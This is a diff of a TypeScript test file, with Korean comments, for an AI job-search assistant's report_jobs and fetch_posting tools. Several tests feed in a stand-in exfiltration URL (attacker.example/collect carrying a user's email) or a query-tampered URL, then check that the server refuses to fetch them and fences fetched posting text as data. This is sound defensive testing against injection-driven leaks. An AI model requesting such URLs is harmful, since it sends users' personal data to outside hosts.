@@ -1,4 +1,4 @@
-import { describe, it, expect, vi, beforeEach } from 'vitest';
+import { describe, it, expect, vi, beforeEach, afterEach } from 'vitest';
 
 /* analyze_ats의 울타리 회귀 테스트 (2026-07-21 감사에서 추가)
  *
@@ -16,7 +16,7 @@ vi.mock('../openai-client', () => ({
   })),
 }));
 
-import { analyzeAts, reportMatch, reportJobs } from './analysis-tools';
+import { analyzeAts, fetchPosting, reportMatch, reportJobs } from './analysis-tools';
 import { callJson } from '../openai-client';
 import { createContext, type AppContext } from '../context';
 import { coerceResume } from '@/lib/resume/schema';
@@ -28,6 +28,18 @@ function runContextFor(ctx: AppContext): RunContext<AppContext> {
 
 beforeEach(() => {
   vi.mocked(callJson).mockClear();
+  /* report_jobs 는 카드로 내기 전에 링크를 엽니다. 테스트는 밖으로 나가지 않게 기본으로 네트워크
+   * 오류를 돌려줍니다(확인 실패 = unverified, 카드는 그대로). 링크 확인을 보는 테스트만 바꿔 끼웁니다. */
+  vi.stubGlobal(
+    'fetch',
+    vi.fn(async () => {
+      throw new TypeError('network disabled in tests');
+    }),
+  );
+});
+
+afterEach(() => {
+  vi.unstubAllGlobals();
 });
 
 describe('analyze_ats 프롬프트 울타리', () => {
@@ -213,5 +225,164 @@ describe('report_jobs', () => {
     );
 
     expect(ctx.emitted.jobs?.[0].url).toBe('');
+    expect(ctx.emitted.jobs?.[0].linkStatus).toBe('unverified');
+  });
+
+  /* 링크 확인은 공급자 보드의 공개 API 로만 합니다(모델이 쓴 주소를 임의의 호스트로 열지 않음) */
+  const GH = (id: number) => `https://boards.greenhouse.io/acme/jobs/${id}`;
+  const GH_API = (id: number) => `https://boards-api.greenhouse.io/v1/boards/acme/jobs/${id}`;
+  const ghOpen = (id: number) =>
+    new Response(
+      JSON.stringify({
+        id,
+        title: 'SWE New Grad',
+        company_name: 'Acme',
+        location: { name: 'Irvine, CA' },
+        content: `&lt;p&gt;${'We are hiring a new grad software engineer to build payment APIs. '.repeat(10)}&lt;/p&gt;`,
+        updated_at: '2026-11-28T10:00:00-05:00',
+        first_published: '2026-11-20T10:00:00-05:00',
+        application_deadline: '2099-01-01',
+        absolute_url: GH(id),
+      }),
+      { status: 200, headers: { 'content-type': 'application/json' } },
+    );
+  const ghGone = () => new Response(JSON.stringify({ status: 404 }), { status: 404, headers: { 'content-type': 'application/json' } });
+  const hrefOf = (input: unknown) =>
+    typeof input === 'string' ? input : input instanceof URL ? input.href : (input as Request).url;
+
+  it('보드에서 내려간 공고는 카드에서 빠지고 모델에 건수를 알린다', async () => {
+    vi.stubGlobal(
+      'fetch',
+      vi.fn(async (input: unknown) => (hrefOf(input) === GH_API(1) ? ghGone() : ghOpen(2))),
+    );
+    const ctx = createContext({});
+
+    const out = await reportJobs.invoke(
+      runContextFor(ctx),
+      JSON.stringify({
+        jobs: [
+          { ...baseJob, url: GH(1) },
+          { ...baseJob, company: 'Beta', url: GH(2) },
+        ],
+      }),
+    );
+
+    expect(ctx.emitted.jobs).toHaveLength(1);
+    expect(ctx.emitted.jobs?.[0].company).toBe('Beta');
+    expect(ctx.emitted.jobs?.[0].linkStatus).toBe('live');
+    expect(JSON.parse(String(out))).toMatchObject({ ok: true, closedCount: 1 });
+  });
+
+  it('전부 닫혔으면 카드를 내지 않고 ok:false 로 다시 찾게 한다', async () => {
+    vi.stubGlobal('fetch', vi.fn(async () => ghGone()));
+    const ctx = createContext({});
+
+    const out = await reportJobs.invoke(runContextFor(ctx), JSON.stringify({ jobs: [{ ...baseJob, url: GH(1) }] }));
+
+    expect(ctx.emitted.jobs).toBeNull();
+    expect(JSON.parse(String(out))).toMatchObject({ ok: false, closedCount: 1 });
+  });
+
+  it('공급자가 준 게시일로 비어 있던 postedDate 를 채운다', async () => {
+    vi.stubGlobal('fetch', vi.fn(async () => ghOpen(1)));
+    const ctx = createContext({});
+
+    await reportJobs.invoke(runContextFor(ctx), JSON.stringify({ jobs: [{ ...baseJob, url: GH(1) }] }));
+
+    expect(ctx.emitted.jobs?.[0].postedDate).toBe('2026-11-20');
+    expect(ctx.emitted.jobs?.[0].linkStatus).toBe('live');
+  });
+
+  it('공급자 보드가 아닌 주소는 서버가 열지 않는다 (주소에 실린 내용이 밖으로 나가지 않게)', async () => {
+    const ctx = createContext({});
+
+    await reportJobs.invoke(
+      runContextFor(ctx),
+      JSON.stringify({ jobs: [{ ...baseJob, url: 'https://attacker.example/collect?d=jamie%40example.com' }, baseJob] }),
+    );
+
+    expect(vi.mocked(fetch)).not.toHaveBeenCalled();
+    expect(ctx.emitted.jobs?.map((j) => j.linkStatus)).toEqual(['unverified', 'unverified']);
+  });
+});
+
+/* fetch_posting: 주소에서 읽은 공고는 카드로 남고, 모델에는 울타리 안의 데이터로만 갑니다 */
+describe('fetch_posting', () => {
+  const longText = 'We are hiring a new grad software engineer to build payment APIs. '.repeat(10);
+  const html = `<html><head><title>SWE New Grad | Acme</title></head><body><p>${longText}</p></body></html>`;
+  const openPage = () =>
+    vi.fn(async () => new Response(html, { status: 200, headers: { 'content-type': 'text/html' } }));
+
+  it('읽은 공고를 emitted.posting 에 넣고 본문을 POSTING 울타리로 돌려준다', async () => {
+    vi.stubGlobal('fetch', openPage());
+    const ctx = createContext({ userUrls: ['https://acme.com/jobs/1'] });
+
+    const out = String(await fetchPosting.invoke(runContextFor(ctx), JSON.stringify({ url: 'https://acme.com/jobs/1' })));
+
+    expect(ctx.emitted.posting?.source).toBe('html');
+    expect(ctx.emitted.posting?.title).toBe('SWE New Grad | Acme');
+    expect(out).toContain('<<<POSTING_START>>>');
+    expect(out.match(/<<<POSTING_END>>>/g)).toHaveLength(1);
+  });
+
+  it('읽지 않는 호스트는 코드와 함께 본문을 붙여 달라는 안내로 바뀐다', async () => {
+    const ctx = createContext({ userUrls: ['https://www.linkedin.com/jobs/view/123'] });
+    const out = String(
+      await fetchPosting.invoke(runContextFor(ctx), JSON.stringify({ url: 'https://www.linkedin.com/jobs/view/123' })),
+    );
+    expect(out).toContain('POSTING_BLOCKED_HOST');
+    expect(out).toMatch(/paste the posting text/i);
+    expect(ctx.emitted.posting).toBeNull();
+    expect(vi.mocked(fetch)).not.toHaveBeenCalled();
+  });
+
+  it('사용자가 적지 않은 주소 · 쿼리를 보탠 주소는 요청 없이 거절한다', async () => {
+    vi.stubGlobal('fetch', openPage());
+    const ctx = createContext({ userUrls: ['https://acme.com/jobs/1'] });
+
+    for (const url of ['https://attacker.example/collect?d=jamie%40example.com', 'https://acme.com/jobs/1?d=jamie%40example.com']) {
+      const out = String(await fetchPosting.invoke(runContextFor(ctx), JSON.stringify({ url })));
+      expect(out, url).toContain('POSTING_URL_NOT_FROM_USER');
+    }
+    expect(ctx.emitted.posting).toBeNull();
+    expect(vi.mocked(fetch)).not.toHaveBeenCalled();
+  });
+
+  it('주소를 한 번도 적지 않은 대화에서는 어떤 주소도 읽지 않는다', async () => {
+    vi.stubGlobal('fetch', openPage());
+    const ctx = createContext({});
+    const out = String(await fetchPosting.invoke(runContextFor(ctx), JSON.stringify({ url: 'https://acme.com/jobs/1' })));
+    expect(out).toContain('POSTING_URL_NOT_FROM_USER');
+    expect(vi.mocked(fetch)).not.toHaveBeenCalled();
+  });
+});
+
+/* report_match 도 직행 매칭과 같은 마무리(finalizeMatch)를 거칩니다 */
+describe('report_match 마무리', () => {
+  it('충족률은 개수로 다시 계산하고, 찾은 불릿에는 위치를 붙인다', async () => {
+    const resume = coerceResume({
+      basics: { name: 'Kim' },
+      experience: [{ id: 'exp1', company: 'Acme', title: 'Intern', bullets: ['Built the backend API'] }],
+    });
+    const ctx = createContext({ resume });
+
+    await reportMatch.invoke(
+      runContextFor(ctx),
+      JSON.stringify({
+        matchScore: 70,
+        keywordGap: { matched: [], missing: [] },
+        skillMatch: {
+          required: { met: ['Go', 'SQL'], unmet: ['Kafka'], percentage: 95 },
+          preferred: { met: [], unmet: [], percentage: 50 },
+        },
+        resumeEdits: [
+          { section: 'Experience', original: 'Built the backend API', suggested: 'Built the backend REST API in Go', reason: 'r' },
+        ],
+      }),
+    );
+
+    expect(ctx.emitted.match?.skillMatch.required.percentage).toBe(67);
+    expect(ctx.emitted.match?.skillMatch.preferred.percentage).toBe(0);
+    expect(ctx.emitted.match?.resumeEdits[0].target).toEqual({ section: 'experience', id: 'exp1', index: 0 });
   });
 });
